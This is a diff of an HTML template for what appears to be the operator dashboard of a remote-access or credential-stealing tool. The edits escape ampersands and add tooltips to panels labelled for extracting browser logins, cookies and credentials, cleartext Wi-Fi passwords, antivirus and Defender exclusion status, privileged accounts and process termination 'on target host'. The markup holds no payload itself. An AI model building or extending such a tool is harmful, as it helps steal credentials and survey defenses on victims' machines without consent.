@@ -5077,7 +5252,7 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
       </div>
 
       <div class="telemetry-card">
-        <div style="font-size: 0.85rem; color: var(--neon-cyan); font-weight: bold; margin-bottom: 15px; border-bottom: 1px solid rgba(0,242,255,0.3); padding: 0 0 8px 0;">MEMORY, STORAGE & ENVIRONMENT</div>
+        <div style="font-size: 0.85rem; color: var(--neon-cyan); font-weight: bold; margin-bottom: 15px; border-bottom: 1px solid rgba(0,242,255,0.3); padding: 0 0 8px 0;">MEMORY, STORAGE &amp; ENVIRONMENT <span class="info-trigger" onclick="showInfo(event, 'MEMORY_ENVIRONMENT', 'System RAM capacity, primary disk storage space, sandbox/VM integrity status, active user account, and process security privilege level.')">INFO</span></div>
         <div class="telemetry-item"><div class="telemetry-label">TOTAL SYSTEM RAM</div><div class="telemetry-val" style="color:var(--neon-green); font-weight:bold;">%s</div></div>
         <div class="telemetry-item"><div class="telemetry-label">PRIMARY DISK CAPACITY</div><div class="telemetry-val">TOTAL: %s &nbsp;//&nbsp; FREE: <span style="color:var(--neon-green);">%s</span></div></div>
         <div class="telemetry-item"><div class="telemetry-label">ENVIRONMENT INTEGRITY</div><div class="telemetry-val" style="color:%s; font-weight:bold;">%s</div></div>
@@ -5092,7 +5267,7 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
     <!-- Live Process Explorer Card -->
     <div class="telemetry-card" style="margin-top: 20px;">
       <div style="display:flex; justify-content:space-between; align-items:center; margin-bottom: 15px; border-bottom: 1px solid rgba(0,242,255,0.3); padding-bottom: 8px;">
-        <div style="font-size: 0.85rem; color: var(--neon-cyan); font-weight: bold;">LIVE PROCESS EXPLORER & TASK MANAGER</div>
+        <div style="font-size: 0.85rem; color: var(--neon-cyan); font-weight: bold;">LIVE PROCESS EXPLORER &amp; TASK MANAGER <span class="info-trigger" onclick="showInfo(event, 'PROCESS_MANAGER', 'View active background processes and terminate specific PIDs on target host.')">INFO</span></div>
         <input type="text" id="proc-search-input" oninput="renderProcTable(window.allProcs||[])" placeholder="Search PID or Name..." style="padding:5px 12px; background:#000; border:1px solid rgba(0,242,255,0.4); color:#fff; border-radius:6px; font-size:0.7rem; font-family:monospace; outline:none; width:180px;">
       </div>
       <div style="overflow-x:auto; max-height:360px;">
@@ -5116,7 +5291,7 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
 
     <!-- Browser Intelligence Card -->
     <div class="telemetry-card" style="margin-top: 20px;">
-      <div style="font-size: 0.85rem; color: var(--neon-cyan); font-weight: bold; margin-bottom: 15px; border-bottom: 1px solid rgba(0,242,255,0.3); padding-bottom: 8px;">STORED BROWSER PROFILES & INTELLIGENCE</div>
+      <div style="font-size: 0.85rem; color: var(--neon-cyan); font-weight: bold; margin-bottom: 15px; border-bottom: 1px solid rgba(0,242,255,0.3); padding-bottom: 8px;">STORED BROWSER PROFILES &amp; INTELLIGENCE <span class="info-trigger" onclick="showInfo(event, 'BROWSER_INTELLIGENCE', 'Detect active browser profiles, stored login databases, cookies, and user credentials.')">INFO</span></div>
       <div style="overflow-x:auto;">
         <table style="width:100%%; border-collapse:collapse; font-size:0.75rem;">
           <thead>
@@ -5124,7 +5299,7 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
               <th style="padding:8px;">BROWSER</th>
               <th style="padding:8px;">PROFILE</th>
               <th style="padding:8px;">ACTIVE USER</th>
-              <th style="padding:8px;">PROFILE PATH & STATUS</th>
+              <th style="padding:8px;">PROFILE PATH &amp; STATUS</th>
             </tr>
           </thead>
           <tbody id="browser-intel-body">
@@ -5136,7 +5311,7 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
 
     <div class="telemetry-grid" style="margin-top: 20px;">
       <div class="telemetry-card">
-        <div style="font-size: 0.85rem; color: var(--neon-cyan); font-weight: bold; margin-bottom: 15px; border-bottom: 1px solid rgba(0,242,255,0.3); padding: 0 0 8px 0;">SAVED WI-FI PROFILES & PASSWORDS</div>
+        <div style="font-size: 0.85rem; color: var(--neon-cyan); font-weight: bold; margin-bottom: 15px; border-bottom: 1px solid rgba(0,242,255,0.3); padding: 0 0 8px 0;">SAVED WI-FI PROFILES &amp; PASSWORDS <span class="info-trigger" onclick="showInfo(event, 'WIFI_CREDENTIALS', 'Extract saved Wi-Fi network names (SSID) and cleartext WPA2/WPA3 pre-shared keys.')">INFO</span></div>
         <div class="telemetry-item">
           <div class="telemetry-label">EXTRACTED WI-FI CREDENTIALS</div>
           <pre style="color:var(--neon-green); font-size:0.75rem; white-space:pre-wrap; margin:0; word-break:break-all; background:rgba(0,0,0,0.4); padding:10px; border-radius:6px; border:1px solid rgba(57,255,20,0.2);">%s</pre>
@@ -5144,7 +5319,7 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
       </div>
 
       <div class="telemetry-card">
-        <div style="font-size: 0.85rem; color: var(--neon-cyan); font-weight: bold; margin-bottom: 15px; border-bottom: 1px solid rgba(0,242,255,0.3); padding: 0 0 8px 0;">ENDPOINT SECURITY & DEFENSES</div>
+        <div style="font-size: 0.85rem; color: var(--neon-cyan); font-weight: bold; margin-bottom: 15px; border-bottom: 1px solid rgba(0,242,255,0.3); padding: 0 0 8px 0;">ENDPOINT SECURITY &amp; DEFENSES <span class="info-trigger" onclick="showInfo(event, 'SECURITY_DEFENSES', 'Query active antivirus products, Windows Defender status, macOS Gatekeeper, FileVault, and Linux SELinux/UFW firewall status.')">INFO</span></div>
         <div class="telemetry-item">
           <div class="telemetry-label">OS SECURITY & ANTIVIRUS STATUS</div>
           <div class="telemetry-val" style="color:var(--neon-green); font-weight:bold;">%s</div>
@@ -5158,7 +5333,7 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
 
     <div class="telemetry-card" style="margin-top: 20px;">
       <div style="display:flex; justify-content:space-between; align-items:center; margin-bottom: 15px; border-bottom: 1px solid rgba(0,242,255,0.3); padding-bottom: 8px;">
-        <div style="font-size: 0.85rem; color: var(--neon-cyan); font-weight: bold;">ELEVATED SYSTEM INTELLIGENCE & PRIVILEGED ACCOUNTS</div>
+        <div style="font-size: 0.85rem; color: var(--neon-cyan); font-weight: bold;">ELEVATED SYSTEM INTELLIGENCE &amp; PRIVILEGED ACCOUNTS <span class="info-trigger" onclick="showInfo(event, 'PRIVILEGED_INTELLIGENCE', 'Query local user accounts, Windows Defender exclusions, open listening ports, and system routing tables.')">INFO</span></div>
         <button id="sudo-btn-hw" type="button" onclick="elevateRootHardware()" class="btn btn-small" style="%s padding:4px 12px !important; font-size:0.65rem !important; border-radius: 6px !important; font-family:'Orbitron', sans-serif !important;">%s</button>
       </div>
       <div style="display:grid; grid-template-columns: 1fr 1fr; gap: 15px;">
@@ -5182,7 +5357,7 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
     </div>
 
     <div class="telemetry-card" style="margin-top: 20px;">
-      <div style="font-size: 0.85rem; color: var(--neon-cyan); font-weight: bold; margin-bottom: 15px; border-bottom: 1px solid rgba(0,242,255,0.3); padding: 0 0 8px 0;">NETWORK & HARDWARE INTERFACES</div>
+      <div style="font-size: 0.85rem; color: var(--neon-cyan); font-weight: bold; margin-bottom: 15px; border-bottom: 1px solid rgba(0,242,255,0.3); padding: 0 0 8px 0;">NETWORK &amp; HARDWARE INTERFACES <span class="info-trigger" onclick="showInfo(event, 'NETWORK_INTERFACES', 'Local IPv4/IPv6 addresses, MAC addresses, and active physical network interface adapters.')">INFO</span></div>
       <div style="display:grid; grid-template-columns: 1fr 1fr; gap: 15px;">
         <div class="telemetry-item"><div class="telemetry-label">LOCAL ENDPOINT IP</div><div class="telemetry-val" style="color:var(--neon-cyan); font-weight:bold;">%s</div></div>
         <div class="telemetry-item"><div class="telemetry-label">HARDWARE MAC ADDRESS(ES)</div><div class="telemetry-val" style="color:var(--neon-green); font-size:0.75rem;">%s</div></div>
